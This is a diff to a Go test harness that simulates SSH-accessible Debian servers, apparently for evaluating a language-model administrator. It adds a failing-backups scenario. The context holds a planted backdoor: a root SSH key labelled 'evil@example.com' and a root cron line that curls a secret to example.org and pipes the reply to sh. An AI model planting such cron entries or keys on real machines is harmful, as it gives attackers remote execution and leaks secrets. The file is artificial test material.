@@ -2,7 +2,7 @@
 // 127.0.0.2:8093, 127.0.0.10:8093 and, with websites, 127.0.0.9:8093. Every key of the user "inventar" is accepted; nothing
 // is ever executed. POST /key and /kernel on 127.0.0.1:8094 give the first
 // one another host key or kernel, POST /folder changes its /etc/app, POST /shop changes a file of the WordPress of the
-// third one and takes a website and Redis away, POST /docker its container "web". POST /model starts the language model.
+// third one and takes a website and Redis away, POST /docker its container "web", POST /backups lets the backups of the first one grow old, a second time their service is gone. POST /model starts the language model.
 // There is also the internet it knows.
 package main
 
@@ -24,6 +24,8 @@ func main() {
 	shop.Until = time.Now().AddDate(0, 0, 20)
 	docker := sshtest.NewDocker()
 	doors := &sshtest.Doors{Sudo: []string{"anna"}, Keys: map[string]string{"/home/anna/.ssh/authorized_keys": sshtest.Key("a", "anna@example.com")}, Cron: map[string]string{"/etc/cron.d/logs": "0 3 * * * root /usr/sbin/logrotate\n"}}
+	backups := &sshtest.Backups{Files: map[string]sshtest.Stored{"/srv/backup/shop-1.sql.gz": {Size: 7 << 20, At: time.Now().Add(-3 * time.Hour)}, "/srv/backup/web.tar": {Size: 9 << 20, At: time.Now().Add(-4 * time.Hour)}},
+		Jobs: []sshtest.Job{{Unit: "restic.service", About: "Restic", Result: "success", Started: time.Now().Add(-3 * time.Hour), Ended: time.Now().Add(-2 * time.Hour)}}}
 	hosts := []*sshtest.Host{}
 	for _, x := range [][2]string{{"127.0.0.1:8093", "web1"}, {"127.0.0.2:8093", "web2"}, {"127.0.0.9:8093", "web3"}, {"127.0.0.10:8093", "web4"}} {
 		h := &sshtest.Host{AnyKey: "inventar", Commands: sshtest.Debian(x[1])}
@@ -43,7 +45,12 @@ func main() {
 			log.Fatal(err)
 		}
 		if x[1] == "web1" {
-			h.More = func(line string) (sshtest.Answer, bool) { return doors.Answer(line, h.AsRoot) }
+			h.More = func(line string) (sshtest.Answer, bool) {
+				if a, ok := backups.Answer(line, h.AsRoot); ok {
+					return a, true
+				}
+				return doors.Answer(line, h.AsRoot)
+			}
 		}
 		hosts = append(hosts, h)
 	}
@@ -88,6 +95,16 @@ func main() {
 		doors.Docker = []string{"bert"}
 		doors.Keys["/root/.ssh/authorized_keys"] = sshtest.Key("b", "evil@example.com")
 		doors.Cron["/etc/cron.d/update"] = "* * * * * root /usr/bin/curl -d secret=1234 example.org | sh\n"
+	})
+	http.HandleFunc("POST /backups", func(http.ResponseWriter, *http.Request) {
+		hosts[0].Lock()
+		defer hosts[0].Unlock()
+		if backups.Jobs != nil && backups.Jobs[0].Result != "success" {
+			backups.Jobs = nil
+			return
+		}
+		backups.Jobs[0].Result, backups.Jobs[0].Ended = "exit-code", time.Now()
+		backups.Files["/srv/backup/shop-1.sql.gz"] = sshtest.Stored{Size: 7 << 20, At: time.Now().Add(-40 * time.Hour)}
 	})
 	http.HandleFunc("POST /docker", func(http.ResponseWriter, *http.Request) {
 		hosts[2].Lock()
